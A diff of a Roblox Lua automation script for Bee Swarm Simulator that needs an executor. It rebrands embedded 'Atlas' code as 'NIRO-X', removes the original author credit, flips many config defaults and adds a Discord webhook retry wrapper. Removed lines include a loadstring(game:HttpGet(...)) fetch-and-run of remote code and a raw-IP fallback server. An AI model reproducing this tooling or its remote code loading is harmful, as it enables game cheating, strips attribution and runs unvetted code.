 addToggle(homeCtrlBody, "Status widget", function() return Config.statusWidget end, function(v) Config.statusWidget = v; StatusWidget.Visible = v end, { pageId = "home", cardTitle = "Session Controls" })
-addToggle(homeCtrlBody, "Console widget", function() return Config.consoleWidget ~= false end, function(v) Config.consoleWidget = v; ConsoleWidget.Visible = v end, { pageId = "home", cardTitle = "Controls" })
 addToggle(homeCtrlBody, "FPS monitor", function() return Config.fpsMonitor end, function(v) Config.fpsMonitor = v; FPSWidget.Visible = v end, { pageId = "home", cardTitle = "Session Controls" })
 addToggle(homeCtrlBody, "Auto rejoin", function() return Config.autoRejoin end, function(v) Config.autoRejoin = v end, { pageId = "home", cardTitle = "Session Controls" })
 addToggle(homeCtrlBody, "Relaunch", function() return Config.relaunch end, function(v) Config.relaunch = v end, { pageId = "home", cardTitle = "Session Controls" })
@@ -6567,7 +11020,7 @@ UI.BootLogo = Utils.new("Frame", {
 	ZIndex = 203,
 }, UI.BootLockup)
 UI.BootLogoScale = Utils.new("UIScale", { Scale = 0 }, UI.BootLogo)
-registerLogo(UI.BootLogo, 58)
+registerLogo(UI.BootLogo, 42)
 
 UI.BootTitle = Utils.new("TextLabel", {
 	AnchorPoint = Vector2.new(0, 0.5),
@@ -6917,7 +11370,7 @@ end, true)
 local popCard = select(2, makeCard(cfgR, "NIRO-X Popups", false, 3))
 NiroTrack.spawn(function()
 	while Runtime.alive do
-		local engine = niroEngine()
+		local engine = getNiroXEngine()
 		if engine and type(engine.popups) == "table" and #engine.popups > 0 then
 			for index, entry in ipairs(engine.popups) do
 				addButton(popCard, entry.label, entry.label, function()
@@ -7025,7 +11478,7 @@ addSlider(whMain, "Webhook Send Interval", 1, 60, function() return Config.webho
 addSlider(whMain, "Graph Send Interval", 5, 180, function() return Config.graphIntervalMin end, function(v) Config.graphIntervalMin = v end, "m", { step = 5, pageId = "webhook", cardTitle = "Discord Webhook" })
 
 local whDash = select(2, makeCard(whL, "Dashboard Connection", true, 2))
-addKeyInput(whDash, "Dashboard Key", "Paste your n1ro_ key from the dashboard", function() return Config.dashboardKey end, function(v) Config.dashboardKey = v end)
+addKeyInput(whDash, "Dashboard Key", "Paste your mxst_ key from the dashboard", function() return Config.dashboardKey end, function(v) Config.dashboardKey = v end)
 addNote(whDash, "Generate a key on the dashboard and paste it above.")
 addToggle(whDash, "Remote control from dashboard", function() return Config.remoteControl end, function(v) Config.remoteControl = v end, { pageId = "webhook", cardTitle = "Dashboard Connection" })
 addButton(whDash, "Dashboard connection", "Sync now", function()
@@ -7068,30 +11521,31 @@ for i = 1, 40 do
 end
 
 local dFps = select(2, makeCard(dbgL, "Performance", false, 2))
-addToggle(dFps, "Hide Tokens", function() return antiLagGet("tokens") end, function(v) antiLagSet("tokens", v) end, { pageId = "debug", cardTitle = "Performance" })
-addToggle(dFps, "Hide Particles", function() return antiLagGet("particles") end, function(v) antiLagSet("particles", v) end, { pageId = "debug", cardTitle = "Performance" })
-addToggle(dFps, "Hide Precise Targets", function() return antiLagGet("precise") end, function(v) antiLagSet("precise", v) end, { pageId = "debug", cardTitle = "Performance" })
-addToggle(dFps, "Hide Duped Tokens", function() return antiLagGet("dupedtokens") end, function(v) antiLagSet("dupedtokens", v) end, { pageId = "debug", cardTitle = "Performance" })
-addToggle(dFps, "Hide Marks", function() return antiLagGet("stations") end, function(v) antiLagSet("stations", v) end, { pageId = "debug", cardTitle = "Performance" })
-addToggle(dFps, "Hide Bees", function() return antiLagGet("bees") end, function(v) antiLagSet("bees", v) end, { pageId = "debug", cardTitle = "Performance" })
-addToggle(dFps, "Hide Flowers", function() return antiLagGet("flowers") end, function(v) antiLagSet("flowers", v) end, { pageId = "debug", cardTitle = "Performance" })
-addToggle(dFps, "Destroy Balloons", function() return antiLagGet("balloons") end, function(v) antiLagSet("balloons", v) end, { pageId = "debug", cardTitle = "Performance" })
-addToggle(dFps, "Destroy Textures", function() return antiLagGet("textures") end, function(v) antiLagSet("textures", v) end, { pageId = "debug", cardTitle = "Performance" })
-addToggle(dFps, "Destroy Decorations", function() return antiLagGet("decorations") end, function(v) antiLagSet("decorations", v) end, { pageId = "debug", cardTitle = "Performance" })
-addToggle(dFps, "Disable 3D Rendering", function() return antiLagGet("norender") end, function(v) antiLagSet("norender", v) end, { pageId = "debug", cardTitle = "Performance" })
-addToggle(dFps, "Hide Other Players", function() return antiLagGet("players") end, function(v) antiLagSet("players", v) end, { pageId = "debug", cardTitle = "Performance" })
-addToggle(dFps, "Hide BSS UI", function() return antiLagGet("bssui") end, function(v) antiLagSet("bssui", v) end, { pageId = "debug", cardTitle = "Performance" })
-addToggle(dFps, "Anti Lag", function() return antiLagGet("main") end, function(v) antiLagSet("main", v) end, { pageId = "debug", cardTitle = "Performance" })
+addToggle(dFps, "Hide Tokens", function() return NiroX.get("tokens") end, function(v) NiroX.set("tokens", v) end, { pageId = "debug", cardTitle = "Performance" })
+addToggle(dFps, "Hide Particles", function() return NiroX.get("particles") end, function(v) NiroX.set("particles", v) end, { pageId = "debug", cardTitle = "Performance" })
+addToggle(dFps, "Hide Precise Targets", function() return NiroX.get("precise") end, function(v) NiroX.set("precise", v) end, { pageId = "debug", cardTitle = "Performance" })
+addToggle(dFps, "Hide Duped Tokens", function() return NiroX.get("dupedtokens") end, function(v) NiroX.set("dupedtokens", v) end, { pageId = "debug", cardTitle = "Performance" })
+addToggle(dFps, "Hide Marks", function() return NiroX.get("stations") end, function(v) NiroX.set("stations", v) end, { pageId = "debug", cardTitle = "Performance" })
+addToggle(dFps, "Hide Bees", function() return NiroX.get("bees") end, function(v) NiroX.set("bees", v) end, { pageId = "debug", cardTitle = "Performance" })
+addToggle(dFps, "Hide Flowers", function() return NiroX.get("flowers") end, function(v) NiroX.set("flowers", v) end, { pageId = "debug", cardTitle = "Performance" })
+addToggle(dFps, "Destroy Balloons", function() return NiroX.get("balloons") end, function(v) NiroX.set("balloons", v) end, { pageId = "debug", cardTitle = "Performance" })
+addToggle(dFps, "Destroy Textures", function() return NiroX.get("textures") end, function(v) NiroX.set("textures", v) end, { pageId = "debug", cardTitle = "Performance" })
+addToggle(dFps, "Destroy Decorations", function() return NiroX.get("decorations") end, function(v) NiroX.set("decorations", v) end, { pageId = "debug", cardTitle = "Performance" })
+addToggle(dFps, "Disable 3D Rendering", function() return NiroX.get("norender") end, function(v) NiroX.set("norender", v) end, { pageId = "debug", cardTitle = "Performance" })
+addToggle(dFps, "Hide Other Players", function() return NiroX.get("players") end, function(v) NiroX.set("players", v) end, { pageId = "debug", cardTitle = "Performance" })
+addToggle(dFps, "Hide BSS UI", function() return NiroX.get("bssui") end, function(v) NiroX.set("bssui", v) end, { pageId = "debug", cardTitle = "Performance" })
+addToggle(dFps, "Anti Lag", function() return NiroX.get("main") end, function(v) NiroX.set("main", v) end, { pageId = "debug", cardTitle = "Performance" })
 
 local dTools = select(2, makeCard(dbgR, "Tools", false, 1))
 addToggle(dTools, "Verbose logging", function() return Config.verboseLogging end, function(v) Config.verboseLogging = v end, { pageId = "debug", cardTitle = "Tools" })
+addToggle(dTools, "Draw path overlay", function() return Config.drawPathOverlay end, function(v) Config.drawPathOverlay = v; if not v then Mover.updatePathVisual(Vector3.zero, Vector3.zero) end end, { pageId = "debug", cardTitle = "Tools" })
 addToggle(dTools, "Anti-AFK", function() return Config.antiAFK end, function(v) Config.antiAFK = v end, { pageId = "debug", cardTitle = "Tools" })
 addButton(dTools, "Dump live state to console", "Dump", function()
 	Logger.info(string.format("[State] task=%s field=%s honey=%s/h fps=%d", Stats.currentTask, Stats.currentField, Utils.fmtHoney(Stats.honeyPerHour), Stats.fps))
 	showToast("State dumped to Console")
 end, false)
 addButton(dTools, "Reload automation loop", "Reload", function()
-	local engine = niroEngine()
+	local engine = getNiroXEngine()
 	if engine then
 		pcall(engine.stop)
 		task.wait(0.15)
@@ -7135,73 +11589,8 @@ bindTheme(conSt, "Color", "ln")
 Utils.pad(ConBox, 8, 8, 8, 8)
 Utils.new("UIListLayout", { Padding = UDim.new(0, 2), SortOrder = Enum.SortOrder.LayoutOrder }, ConBox)
 
-local ConOverlay = Utils.new("Frame", {
-	Name = "ConsoleOverlay",
-	Size = UDim2.fromOffset(368, 232),
-	Position = UDim2.new(1, -380, 0, 380),
-	BackgroundTransparency = 0.05,
-	Visible = false,
-	ClipsDescendants = true,
-	ZIndex = 60,
-}, ScreenGui)
-bindTheme(ConOverlay, "BackgroundColor3", "bg0")
-Utils.corner(ConOverlay, 12)
-local conOvStroke = Utils.stroke(ConOverlay, accentColor(), 1, 0.7)
-bindTheme(conOvStroke, "Color", "ln")
-Utils.new("TextLabel", {
-	Position = UDim2.fromOffset(12, 8),
-	Size = UDim2.fromOffset(120, 20),
-	BackgroundTransparency = 1,
-	Font = Enum.Font.GothamBold,
-	TextSize = 12,
-	TextXAlignment = Enum.TextXAlignment.Left,
-	Text = "Console",
-	ZIndex = 61,
-}, ConOverlay)
-local ovFilter = Utils.new("TextButton", {
-	Position = UDim2.fromOffset(200, 8),
-	Size = UDim2.fromOffset(110, 20),
-	Font = Enum.Font.GothamMedium,
-	TextSize = 10,
-	Text = "Level: All",
-	AutoButtonColor = false,
-	ZIndex = 61,
-}, ConOverlay)
-bindTheme(ovFilter, "BackgroundColor3", "c2")
-bindTheme(ovFilter, "TextColor3", "tx")
-Utils.corner(ovFilter, 6)
-local ovClose = Utils.new("TextButton", {
-	Position = UDim2.new(1, -30, 0, 8),
-	Size = UDim2.fromOffset(20, 20),
-	Font = Enum.Font.GothamBold,
-	TextSize = 13,
-	Text = "×",
-	AutoButtonColor = false,
-	ZIndex = 61,
-}, ConOverlay)
-bindTheme(ovClose, "BackgroundColor3", "c2")
-bindTheme(ovClose, "TextColor3", "rd")
-Utils.corner(ovClose, 6)
-local ConOverlayBox = Utils.new("ScrollingFrame", {
-	Position = UDim2.fromOffset(8, 36),
-	Size = UDim2.new(1, -16, 1, -44),
-	BorderSizePixel = 0,
-	ScrollBarThickness = 3,
-	CanvasSize = UDim2.fromOffset(0, 0),
-	AutomaticCanvasSize = Enum.AutomaticSize.Y,
-	ZIndex = 61,
-}, ConOverlay)
-Utils.new("UIListLayout", { Padding = UDim.new(0, 2), SortOrder = Enum.SortOrder.LayoutOrder }, ConOverlayBox)
-ovClose.MouseButton1Click:Connect(function()
-	ConOverlay.Visible = false
-end)
-NiroTrack.conn(RootFrame:GetPropertyChangedSignal("Visible"):Connect(function()
-	ConOverlay.Visible = (not RootFrame.Visible) and Config.consoleOverlay ~= false
-end))
-ConOverlay.Visible = (not RootFrame.Visible) and Config.consoleOverlay ~= false
-
-local function drawConsoleInto(box)
-	for _, ch in ipairs(box:GetChildren()) do
+local function redrawConsole()
+	for _, ch in ipairs(ConBox:GetChildren()) do
 		if ch:IsA("TextLabel") then ch:Destroy() end
 	end
 	local shown = 0
@@ -7212,7 +11601,7 @@ local function drawConsoleInto(box)
 			if e.level == "TASK" then
 				color = Color3.fromRGB(143, 180, 255)
 			elseif e.level == "WARN" then
-				color = Color3.fromRGB(250, 204, 21)
+				color = accentColor()
 			elseif e.level == "ERROR" then
 				color = Utils.hex(UI.theme.rd)
 			end
@@ -7227,7 +11616,7 @@ local function drawConsoleInto(box)
 				TextColor3 = color,
 				Text = "[" .. tostring(e.time) .. "] [" .. tostring(e.level) .. "] " .. tostring(e.text),
 				LayoutOrder = i,
-			}, box)
+			}, ConBox)
 		end
 	end
 	if shown == 0 then
@@ -7240,18 +11629,13 @@ local function drawConsoleInto(box)
 			TextColor3 = Utils.hex(UI.theme.mu),
 			Text = "[System] Waiting for task logs...",
 			LayoutOrder = 1,
-		}, box)
+		}, ConBox)
 	end
 	task.defer(function()
-		if box and box.Parent then
-			box.CanvasPosition = Vector2.new(0, 999999)
+		if ConBox and ConBox.Parent then
+			ConBox.CanvasPosition = Vector2.new(0, 999999)
 		end
 	end)
-end
-
-local function redrawConsole()
-	drawConsoleInto(ConBox)
-	drawConsoleInto(ConOverlayBox)
 end
 
 UI.redrawConsole = redrawConsole
@@ -7275,14 +11659,6 @@ end)
 clearBtn.MouseButton1Click:Connect(function()
 	Logger.clear()
 	redrawConsole()
-end)
-ovFilter.MouseButton1Click:Connect(function()
-	openDropdown(ovFilter, filterOpts, conFilter, function(nv)
-		conFilter = nv
-		filterBtn.Text = "Level: " .. conFilter
-		ovFilter.Text = "Level: " .. conFilter
-		redrawConsole()
-	end)
 end)
 
 end)
@@ -7585,16 +11961,14 @@ local function shutdown()
 	if Runtime.shutdownDone then return end
 	Runtime.shutdownDone = true
 	Runtime.alive = false
-	if ScreenGui then pcall(function() ScreenGui.Enabled = false end) end
-	if _G.niroXPopups then pcall(function() _G.niroXPopups:Destroy() end) end
 	NiroTrack.stop()
-	for _, tween in ipairs(TrackedTweens) do pcall(function() tween:Cancel() end) end
-	table.clear(TrackedTweens)
 	Runtime.generation = Runtime.generation + 1
 	Config.running = false
-	local engine = niroEngine()
+	local engine = getNiroXEngine()
 	if engine then pcall(engine.stop) end
+	pcall(NiroX.stop)
 	if ConfigSaver.dirty then pcall(ConfigSaver.flush) end
+	Mover.cancel()
 	if Runtime.walkConn then pcall(function() Runtime.walkConn:Disconnect() end) Runtime.walkConn = nil end
 	local _, shHum = Game.character()
 	if shHum then pcall(Actions.applyWalkSpeed, shHum) end
@@ -7620,13 +11994,11 @@ end
 	local function loadNiroXEngine()
 		if env.NiroXEngine then return env.NiroXEngine end
 		local niroXSource = [=[
-local function LPH_CRASH() end
---Atlas Open Source Code By: Chris128908
+local NiroTrack = { spawn = task.spawn, delay = task.delay, conn = function(c) return c end }
 
 if _G.loading then return end
 _G.loading = true
 if not getthreadidentity or getthreadidentity()<8 then return(cloneref and cloneref(game:GetService("StarterGui")) or game:GetService("StarterGui")):SetCore("SendNotification",{Title="Warning",Text="Your executor is not supported.",Duration=10})end
-
 
 while not game:IsLoaded() do
 	task.wait()
@@ -7651,95 +12023,18 @@ while not localPlayer.PlayerGui:FindFirstChild("LoadingScreenGui") or localPlaye
 	RunService.Heartbeat:Wait()
 end
 
-local userIdFlags = {
-	[3049989742] = true,
-	[2011594783] = true,
-	[5643986803] = true,
-	[4875308344] = true,
-	[829528265] = true,
-	[795072652] = true,
-	[864245956] = true,
-	[868450011] = true,
-	[7885903578] = true,
-	[1514703948] = true,
-	[1372471304] = true,
-	[9323006085] = false,
-	[4236684798] = false,
-	[3170736063] = false,
-	[6139334907] = false,
-	[8990334419] = false,
-	[5061301137] = false,
-	[1594706926] = false,
-	[910593999] = false,
-	[5219716515] = true,
-	[7275384853] = false,
-	[7275387965] = false,
-	[1302138298] = false,
-	[9994685635] = false,
-	[9303608690] = false,
-	[2882988685] = false,
-	[1488718473] = false,
-	[10232524096] = false,
-	[8083296460] = false,
-	[9626638375] = false,
-	[9611135191] = false,
-	[1517347550] = false,
-	[666001566] = false,
-	[529700322] = false,
-	[2976803432] = false,
-	[5002120900] = true,
-	[1602565636] = true,
-	[9534071363] = false,
-	[5657510298] = false,
-	[2411460273] = false,
-	[2988382293] = false,
-	[1115351441] = false,
-	[1553660877] = true,
-	[2429240845] = true,
-	[2560057194] = true,
-	[844665753] = true,
-	[8358076996] = true,
-	[1101749476] = true,
-	[1286119322] = true,
-	[9071846031] = true,
-	[994324675] = true,
-	[674518263] = true,
-	[8509392094] = true,
-	[10492045434] = true,
-	[1980878381] = true,
-	[10186801292] = true,
-	[8264524040] = true,
-	[2001801246] = true,
-	[3482767494] = true,
-	[3329421453] = true,
-	[3912670263] = true,
-	[10467057934] = true,
-	[581077999] = true,
-	[9567573721] = true,
-	[115729619] = true,
-	[1047362715] = true,
-	[2529360366] = true,
-	[10475314436] = false,
-	[8241544048] = false,
-	[8549774025] = false,
-}
-
 local function getUrl(fileName, v5)
 	if fileName == "script.lua" then
 	end
 
-	if fileName == "script.lua" or fileName == "hivehub.lua" then
+	if fileName == "script.lua" then
 		return _G.githuburl and _G.githuburl .. "/" .. fileName or "https://raw.githubusercontent.com/Chris12089/atlasbss/main/" .. fileName
 	end
 
 	if not v5 then
 		return _G.weburl and _G.weburl .. "/" .. fileName or "https://chris12089.github.io/atlas/" .. fileName
 	end
-	return _G.serverurl and _G.serverurl .. "/" .. fileName or "http://88.99.190.15/" .. fileName
-end
-
-if game.PlaceId == 15579077077 then
-	return loadstring(game:HttpGet(getUrl("hivehub.lua")))()
+	return _G.serverurl and _G.serverurl .. "/" .. fileName or "https://chris12089.github.io/atlas/" .. fileName
 end
 
 if game.PlaceId ~= 1537690962 then
@@ -7767,7 +12062,7 @@ local cfg = {
 		autosprinkler = false,
 		autodig = false,
 		fieldinterval = 10,
-		field1 = "Dandelion Field",
+		field1 = "Pepper Patch",
 		field2 = "None",
 		field3 = "None",
 		patternenabled = false,
@@ -7775,36 +12070,36 @@ local cfg = {
 		patternstart = "Center",
 		sprinklerpos = "Center",
 		pattern = "CornerXSnake",
-		autopopstar = true,
-		autogummystar = true,
+		autopopstar = false,
+		autogummystar = false,
 		autoxflame = false,
-		autoscorchingstar = true,
+		autoscorchingstar = false,
 		scorchingscore = 0,
 		autoguidingstar = false,
 		guidingfieldblacklist = false,
 		smileytime = 4,
-		farmcombococonuts = true,
+		farmcombococonuts = false,
 		combofield = false,
 		comboamount = 0,
 		farmblooms = false,
-		farmpetals = true,
+		farmpetals = false,
 		farmbubbles = false,
-		farmcoconuts = true,
-		farmdupedtokens = true,
+		farmcoconuts = false,
+		farmdupedtokens = false,
 		farmfireflies = false,
 		farmfires = false,
 		farmfuzzbombs = false,
 		farmleaves = false,
 		farmmarks = false,
 		farmmeteorshowers = false,
-		farmprecise = true,
-		farmprecisemark = true,
+		farmprecise = false,
+		farmprecisemark = false,
 		trackprecise = false,
 		precisemin = 30,
-		farmpuppyball = true,
-		farmshowers = true,
+		farmpuppyball = false,
+		farmshowers = false,
 		farmtriangulate = false,
-		farmclouds = true,
+		farmclouds = false,
 		farmballoons2 = false,
 		ignorehoneytokens = false,
 		farmposenabled = false,
@@ -7824,15 +12119,15 @@ local cfg = {
 		bestwhitefield = false,
 		goomethod = "Gumdrops",
 		xmas = false,
-		pollen = true,
-		goo = true,
-		mobs = true,
+		pollen = false,
+		goo = false,
+		mobs = false,
 		ants = false,
-		ragetokens = true,
-		puffshrooms = true,
+		ragetokens = false,
+		puffshrooms = false,
 		dupedtokens = false,
 		windshrine = false,
-		memorymatch = true,
+		memorymatch = false,
 		sharebeans = false,
 		craft = false,
 		toys = false,
@@ -7935,13 +12230,13 @@ local cfg = {
 		min = 1,
 	},
 	convert = {
-		convertHoney = true,
+		convertHoney = false,
 		convertHoneyAt = 100,
 		convertHiveBalloon = false,
 		convertHiveBalloonAt = 30,
 		waitBeforeConverting = false,
 		timeToWait = 15,
-		standInPrecise = true,
+		standInPrecise = false,
 		standInPreciseAt = 75,
 		coconut = false,
 		coconutAt = 85,
@@ -7957,8 +12252,8 @@ local cfg = {
 		useEnzymesBalloon = false,
 	},
 	combat = {
-		avoidmobs = true,
-		killAphid = true,
+		avoidmobs = false,
+		killAphid = false,
 		snail = false,
 		killmondochick = false,
 		lootmondo = false,
@@ -7984,7 +12279,7 @@ local cfg = {
 		craboil = false,
 		killcommando = false,
 		commandomethod = "Walk",
-		commandoshell = true,
+		commandoshell = false,
 		commandohelp = false,
 		demonmask = false,
 		dmwhitelist = false,
@@ -8064,13 +12359,13 @@ local cfg = {
 			planter1 = {
 				harvest = false,
 				plant = false,
-				harvestatpercentage = true,
+				harvestatpercentage = false,
 				harvestat = 100,
 				harvestaftertime = false,
 				timetoharvest = 4,
 				ignoresmoking = false,
 				planter = "Plastic Planter",
-				field1 = "Dandelion Field",
+				field1 = "Pepper Patch",
 				field2 = "None",
 				field3 = "None",
 				field4 = "None",
@@ -8079,13 +12374,13 @@ local cfg = {
 			planter2 = {
 				harvest = false,
 				plant = false,
-				harvestatpercentage = true,
+				harvestatpercentage = false,
 				harvestat = 100,
 				harvestaftertime = false,
 				timetoharvest = 4,
 				ignoresmoking = false,
 				planter = "Plastic Planter",
-				field1 = "Dandelion Field",
+				field1 = "Pepper Patch",
 				field2 = "None",
 				field3 = "None",
 				field4 = "None",
@@ -8094,13 +12389,13 @@ local cfg = {
 			planter3 = {
 				harvest = false,
 				plant = false,
-				harvestatpercentage = true,
+				harvestatpercentage = false,
 				harvestat = 100,
 				harvestaftertime = false,
 				timetoharvest = 4,
 				ignoresmoking = false,
 				planter = "Plastic Planter",
-				field1 = "Dandelion Field",
+				field1 = "Pepper Patch",
 				field2 = "None",
 				field3 = "None",
 				field4 = "None",
@@ -8111,12 +12406,12 @@ local cfg = {
 			preset = "Custom",
 			allowedplanters = false,
 			blacklistedfields = false,
-			ignorefielddeg = true,
+			ignorefielddeg = false,
 			ignoresmoking = false,
 			farmfield = false,
 			harvestatpercentage = false,
 			harvestat = 100,
-			harvestaftertime = true,
+			harvestaftertime = false,
 			timetoharvest = 2,
 			comforting = false,
 			motivating = false,
@@ -8147,7 +12442,7 @@ local cfg = {
 				planter2 = { planter = "None", field = "Dandelion Field" },
 				planter3 = { planter = "None", field = "Dandelion Field" },
 				ignoresmoking = false,
-				harvestatpercentage = true,
+				harvestatpercentage = false,
 				harvestat = 100,
 				harvestaftertime = false,
 				timetoharvest = 2,
@@ -8157,7 +12452,7 @@ local cfg = {
 				planter2 = { planter = "None", field = "Dandelion Field" },
 				planter3 = { planter = "None", field = "Dandelion Field" },
 				ignoresmoking = false,
-				harvestatpercentage = true,
+				harvestatpercentage = false,
 				harvestat = 100,
 				harvestaftertime = false,
 				timetoharvest = 2,
@@ -8167,7 +12462,7 @@ local cfg = {
 				planter2 = { planter = "None", field = "Dandelion Field" },
 				planter3 = { planter = "None", field = "Dandelion Field" },
 				ignoresmoking = false,
-				harvestatpercentage = true,
+				harvestatpercentage = false,
 				harvestat = 100,
 				harvestaftertime = false,
 				timetoharvest = 2,
@@ -8177,7 +12472,7 @@ local cfg = {
 				planter2 = { planter = "None", field = "Dandelion Field" },
 				planter3 = { planter = "None", field = "Dandelion Field" },
 				ignoresmoking = false,
-				harvestatpercentage = true,
+				harvestatpercentage = false,
 				harvestat = 100,
 				harvestaftertime = false,
 				timetoharvest = 2,
@@ -8187,7 +12482,7 @@ local cfg = {
 				planter2 = { planter = "None", field = "Dandelion Field" },
 				planter3 = { planter = "None", field = "Dandelion Field" },
 				ignoresmoking = false,
-				harvestatpercentage = true,
+				harvestatpercentage = false,
 				harvestat = 100,
 				harvestaftertime = false,
 				timetoharvest = 2,
@@ -8218,11 +12513,11 @@ local cfg = {
 		preset = "Blue",
 		buydrives = false,
 		usedrives = false,
-		goldcogmowers = true,
+		goldcogmowers = false,
 		trackmobs = false,
 		precise = false,
 		precisemin = 5,
-		cogupgrades = true,
+		cogupgrades = false,
 		upgradesenabled = false,
 		upgrades = false,
 		rerollupgrades = false,
@@ -8263,7 +12558,7 @@ local cfg = {
 		fieldsblacklist = false,
 		rarity3 = false,
 		plant = false,
-		collect = true,
+		collect = false,
 		plantday = false,
 		plantnight = false,
 		amount = false,
@@ -8271,8 +12566,8 @@ local cfg = {
 	},
 	stickbug = {
 		enabled = false,
-		circle = true,
-		totem = true,
+		circle = false,
+		totem = false,
 		loot = false,
 		spawn = false,
 		tickets = false,
@@ -8280,11 +12575,11 @@ local cfg = {
 	},
 	toys = {
 		enabled = false,
-		interrupt = true,
+		interrupt = false,
 		intwhitelist = false,
 		conversions = 2,
 		prog = false,
-		progblender = true,
+		progblender = false,
 		route = false,
 		hiddenstickers = false,
 		meteor = false,
@@ -8312,8 +12607,8 @@ local cfg = {
 		enabled = false,
 		url = "",
 		interval = 5,
-		nectars = true,
-		planters = true,
+		nectars = false,
+		planters = false,
 		balloon = false,
 		drives = false,
 		dappershop = false,
@@ -8710,6 +13005,41 @@ httprequest = function(requestOptions, v25)
 	end
 end
 
+local engineHttpRequest = httprequest
+httprequest = function(requestOptions, label)
+	local url = type(requestOptions) == "table" and tostring(requestOptions.Url or "") or ""
+	if not string.find(url, "/api/webhooks/", 1, true) then
+		return engineHttpRequest(requestOptions, label)
+	end
+	local lastCode, lastErr = nil, nil
+	for attempt = 1, 3 do
+		local ok, result = pcall(http_request, requestOptions)
+		if ok and type(result) == "table" then
+			local code = tonumber(result.StatusCode) or 0
+			if code == 200 or code == 204 then
+				return result.Body
+			end
+			lastCode = code
+			if code == 404 then
+				Logger.warn("NIRO-X webhook 404 (Unknown Webhook): the link was deleted or copied wrong. Create a new webhook in Discord > Channel Settings > Integrations and paste the full link.")
+				return nil
+			end
+			if code == 401 or code == 403 then
+				Logger.warn("NIRO-X webhook rejected (HTTP " .. code .. "): Discord denied access. Check the webhook link.")
+				return nil
+			end
+			local retryAfter = tonumber(result.Headers and result.Headers["Retry-After"]) or 0
+			task.wait(math.max(retryAfter, 2 ^ attempt))
+		else
+			lastErr = tostring(result)
+			task.wait(2 ^ attempt)
+		end
+	end
+	local reason = lastCode and ("HTTP " .. tostring(lastCode)) or ("network error: " .. tostring(lastErr))
+	Logger.warn("NIRO-X webhook failed after 3 tries (" .. reason .. ")")
+	return nil
+end
+
 stopMovement = function()
 	local humanoid = getHumanoid()
 
@@ -8751,7 +13081,7 @@ gameApi.SetupSecureCall = function()
 			local q
 			threadCount += 1
 
-			threads.list[threadCount] = task.spawn(function(...)
+			threads.list[threadCount] = NiroTrack.spawn(function(...)
 				setthreadidentity(5)
 
 				Z, p = pcall(function(...)
@@ -8829,10 +13159,17 @@ end
 
 gameApi.Event = function(api, eventName, ...)
 	local remote = api.Events[eventName]
+	local args = { ... }
+	local result
 	if not remote:IsA("RemoteEvent") then
-		return remote:InvokeServer(...)
+		result = remote:InvokeServer(...)
+	else
+		result = remote:FireServer(...)
 	end
-	return remote:FireServer(...)
+	if eventName == "ItemPackageEvent" and args[1] == "Purchase" and type(args[2]) == "table" and args[2].Type == "Ticket" and result then
+		Stats.ticketsPurchased = (Stats.ticketsPurchased or 0) + (tonumber(args[2].Amount) or 1)
+	end
+	return result
 end
 
 gameApi.CanBuy = function(api, item, costs, v29)
@@ -8879,9 +13216,9 @@ end
 
 local function saveConfig(cacheOnly)
 	if not cacheOnly then
-		writefile("atlas/" .. state.config .. ".json", HttpService:JSONEncode(cfg))
+		writefile("niroX/" .. state.config .. ".json", HttpService:JSONEncode(cfg))
 	else
-		writefile("atlascache-" .. localPlayer.Name .. ".json", HttpService:JSONEncode(cache))
+		writefile("niroXcache-" .. localPlayer.Name .. ".json", HttpService:JSONEncode(cache))
 	end
 end
 
@@ -9036,7 +13373,7 @@ serializeTable = function(value, depth)
 end
 
 threads.Add = function(manager, threadId, callback)
-	local thread = task.spawn(callback)
+	local thread = NiroTrack.spawn(callback)
 
 	if thread then
 		manager.list[threadId] = thread
@@ -9099,14 +13436,15 @@ connections.CancelAll = function(manager)
 	end
 end
 
-local ui = { popups = {} }
+local ui = {}
+local popupRegistry = {}
 local uiParts = {}
 
-if _G.atlas then
-	_G.atlas:Destroy()
+if _G.niroX then
+	_G.niroX:Destroy()
 	local now = os.clock()
 
-	while not (not _G.atlas or not (os.clock() - now < 3)) do
+	while not (not _G.niroX or not (os.clock() - now < 3)) do
 		RunService.Heartbeat:Wait()
 	end
 end
@@ -9119,17 +13457,8 @@ local watchBlooms, watchNpcBees, watchRbcMobs, findMeteor
 do
 	ScreenGui.ScreenInsets = Enum.ScreenInsets.None
 	ScreenGui.Parent = gethui and gethui() or getService("CoreGui")
-	_G.atlas = ScreenGui
-	if _G.niroXPopups then
-		_G.niroXPopups:Destroy()
-	end
-	ui.popupGui = Instance.new("ScreenGui")
-	ui.popupGui.Name = "NiroXPopups"
-	ui.popupGui.ResetOnSpawn = false
-	ui.popupGui.ScreenInsets = Enum.ScreenInsets.None
-	ui.popupGui.DisplayOrder = 1000000
-	ui.popupGui.Parent = ScreenGui.Parent
-	_G.niroXPopups = ui.popupGui
+	_G.niroX = ScreenGui
+	ScreenGui.Enabled = true -- Niro owns the visible interface; NiroX popups still need this on
 	local visible = true
 	local fieldClones = {}
 	local vector2 = Vector2.new(450, 280)
@@ -9150,6 +13479,7 @@ do
 	ImageLabel.Position = UDim2.new(0, 5, 0, 100)
 	ImageLabel.Size = UDim2.new(0, vector22.X, 0, vector22.Y)
 	ImageLabel.Parent = ScreenGui
+	ImageLabel.Visible = false
 	mobileToggleButton = ImageLabel
 
 	local fieldImages = {
@@ -9254,7 +13584,7 @@ do
 		end
 	end))
 
-	local title = _G.title and string.find(string.lower(_G.title), "atlas") and not string.find(string.lower(_G.title), "pre") and not string.find(string.lower(_G.title), "paid") and _G.title or "Atlas Bss"
+	local title = _G.title and string.find(string.lower(_G.title), "niroX") and not string.find(string.lower(_G.title), "pre") and not string.find(string.lower(_G.title), "paid") and _G.title or "NIRO-X Bss"
 	local uicolor = _G.uicolor and _G.uicolor or Color3.fromRGB(41, 74, 122)
 	local isDesktop = ScreenGui.AbsoluteSize.X >= 850 and ScreenGui.AbsoluteSize.Y >= 500
 
@@ -9683,6 +14013,7 @@ do
 		Frame8.Size = UDim2.new(0, vector24.X, 0, vector24.Y)
 		Frame8.Visible = false
 		Frame8.Parent = ScreenGui
+		cardTexture(Frame8)
 		local ScrollingFrame = Instance.new("ScrollingFrame")
 		ScrollingFrame.AutomaticCanvasSize = Enum.AutomaticSize.XY
 		ScrollingFrame.BackgroundTransparency = 1
@@ -9721,7 +14052,7 @@ do
 
 		local clone = uiParts.bar:Clone()
 		local indicator = clone.Indicator
-		clone.Title.Text = "Atlas Console"
+		clone.Title.Text = "NIRO-X Console"
 		clone.Parent = Frame8
 
 		clone.InputBegan:Connect(function(n)
@@ -9799,7 +14130,7 @@ do
 				TextLabel3.Parent = ScrollingFrame
 				table.insert(consoleLabels, TextLabel3)
 
